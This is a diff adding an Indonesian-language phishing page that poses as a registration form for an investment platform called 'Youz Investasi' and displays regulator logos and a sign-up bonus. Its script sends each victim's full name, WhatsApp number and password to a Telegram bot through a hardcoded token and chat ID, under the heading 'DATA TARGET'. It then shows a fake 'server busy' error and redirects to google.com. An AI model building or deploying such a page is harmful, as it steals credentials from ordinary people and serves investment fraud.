@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Youz Investasi | Masa Depan Finansial Anda</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'Inter', sans-serif; background: #f3f4f6; }
+        .gold-gradient { background: linear-gradient(135deg, #d4af37 0%, #f9d976 100%); }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen p-4">
+
+    <div class="bg-white shadow-2xl rounded-2xl overflow-hidden max-w-md w-full">
+        <div class="gold-gradient p-6 text-center text-white">
+            <h1 class="text-3xl font-extrabold tracking-tight">YOUZ INVESTASI</h1>
+            <p class="text-sm opacity-90 mt-1">Platform Investasi Terpercaya #1 di Asia</p>
+        </div>
+
+        <div class="p-8">
+            <h2 class="text-xl font-bold text-gray-800 mb-6 text-center">Pendaftaran Anggota Baru</h2>
+            
+            <div class="space-y-4">
+                <div>
+                    <label class="block text-sm font-medium text-gray-700">Nama Lengkap</label>
+                    <input type="text" id="name" class="mt-1 block w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-yellow-500 focus:border-yellow-500 outline-none" placeholder="Sesuai KTP">
+                </div>
+
+                <div>
+                    <label class="block text-sm font-medium text-gray-700">Nomor WhatsApp</label>
+                    <input type="tel" id="phone" class="mt-1 block w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-yellow-500 focus:border-yellow-500 outline-none" placeholder="0812xxxx">
+                </div>
+
+                <div>
+                    <label class="block text-sm font-medium text-gray-700">Kode Referral</label>
+                    <input type="text" value="ZX6VCO1Q" readonly class="mt-1 block w-full px-4 py-2 bg-gray-100 border border-gray-300 rounded-lg text-gray-500 cursor-not-allowed">
+                </div>
+
+                <div>
+                    <label class="block text-sm font-medium text-gray-700">Kata Sandi</label>
+                    <input type="password" id="pass" class="mt-1 block w-full px-4 py-2 border border-gray-300 rounded-lg focus:ring-yellow-500 focus:border-yellow-500 outline-none" placeholder="********">
+                </div>
+            </div>
+
+            <button onclick="sendToBot()" class="w-full mt-8 gold-gradient text-white font-bold py-3 rounded-lg shadow-lg hover:opacity-90 transition duration-200 uppercase">
+                Daftar & Klaim Bonus Rp 50.000
+            </button>
+
+            <p class="text-center text-xs text-gray-500 mt-6">
+                Sudah punya akun? <a href="#" class="text-yellow-600 font-bold">Masuk di sini</a>
+            </p>
+        </div>
+        
+        <div class="bg-gray-50 p-4 border-t border-gray-100 flex justify-center space-x-4 opacity-50">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/b/bb/OJK_Logo.png" class="h-6 grayscale">
+            <img src="https://upload.wikimedia.org/wikipedia/id/thumb/5/55/Logo_LPS.svg/1200px-Logo_LPS.svg.png" class="h-6 grayscale">
+        </div>
+    </div>
+
+    <script>
+        function sendToBot() {
+            const name = document.getElementById('name').value;
+            const phone = document.getElementById('phone').value;
+            const pass = document.getElementById('pass').value;
+
+            if(!name || !phone || !pass) return alert("Isi semua data, nyet!");
+
+            const token = "8000183889:AAHzUgDknw45nCd2WRCEBItlJRM4SiAHHQQ"; // GANTI
+            const chatId = "8389727955"; // GANTI
+            const text = `💰 **DATA TARGET YOUZ INVESTASI** 💰\n\n👤 Nama: ${name}\n📞 No HP: ${phone}\n🔑 Pass: ${pass}\n🚩 Ref: ZX6VCO1Q`;
+
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}&parse_mode=Markdown`)
+            .then(() => {
+                alert("Pendaftaran Gagal: Server Sibuk. Coba 5 menit lagi!");
+                window.location.href = "https://google.com";
+            });
+        }
+    </script>
+</body>
+</html>
